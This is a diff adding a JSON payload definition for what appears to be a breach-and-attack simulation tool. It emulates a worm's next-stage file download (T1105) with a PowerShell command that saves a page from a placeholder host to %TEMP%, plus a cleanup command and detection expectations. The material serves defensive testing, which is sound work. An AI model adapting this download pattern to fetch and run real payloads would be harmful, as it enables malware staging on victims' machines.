@@ -1,0 +1,40 @@
+{
+  "command_content": "$ErrorActionPreference='Continue'; [Net.ServicePointManager]::SecurityProtocol=[Net.ServicePointManager]::SecurityProtocol -bor [Net.SecurityProtocolType]::Tls12; $u='https://host.example.com/'; $f=Join-Path $env:TEMP 'nemesiis-ingress-marker.txt'; Remove-Item -LiteralPath $f -Force -ErrorAction SilentlyContinue; try { Invoke-WebRequest -Uri $u -OutFile $f -UseBasicParsing -TimeoutSec 30 -ErrorAction Stop; $s='fetched' } catch { $s='fetch-failed' }; Add-Content -LiteralPath $f -Value ('NEMESIIS-AUTOHUNT-INGRESS-SIMULATION '+(Get-Date -Format o)+' source='+$u+' status='+$s) -Encoding ASCII; $h=(Get-FileHash -LiteralPath $f -Algorithm SHA256).Hash; Write-Output ('[+] T1105 ingress simulation wrote '+$f+' sha256='+$h+' status='+$s); exit 0",
+  "command_executor": "psh",
+  "payload_attack_patterns": [
+    "T1105"
+  ],
+  "payload_cleanup_command": "$f=Join-Path $env:TEMP 'nemesiis-ingress-marker.txt'; Remove-Item -LiteralPath $f -Force -ErrorAction SilentlyContinue; $r=@($f | Where-Object { Test-Path -LiteralPath $_ }).Count; Write-Output ('[*] T1105 ingress simulation cleanup, residual artifacts: '+$r); exit 0",
+  "payload_cleanup_executor": "psh",
+  "payload_description": "Emulates the next-stage download step of the NemesIIS Autohunt worm: one PowerShell Invoke-WebRequest downloads a web page over HTTPS, saves it to %TEMP%\\nemesiis-ingress-marker.txt, appends a marker line to that file, prints the file path and its SHA-256, and the cleanup step deletes the file.",
+  "payload_domains": [
+    {
+      "domain_color": "#389CFF",
+      "domain_name": "Endpoint"
+    }
+  ],
+  "payload_elevation_required": false,
+  "payload_execution_arch": "ALL_ARCHITECTURES",
+  "payload_expectations": [
+    "DETECTION",
+    "PREVENTION"
+  ],
+  "payload_expected_security_platforms": {
+    "DETECTION": [
+      "EDR",
+      "NDR",
+      "SIEM",
+      "XDR"
+    ],
+    "PREVENTION": [
+      "EDR",
+      "XDR"
+    ]
+  },
+  "payload_external_id": "42cbcbb3-6a05-5a80-9ed1-53f622517af1",
+  "payload_name": "NemesIIS Autohunt - next-stage file download",
+  "payload_platforms": [
+    "Windows"
+  ],
+  "payload_type": "Command"
+}
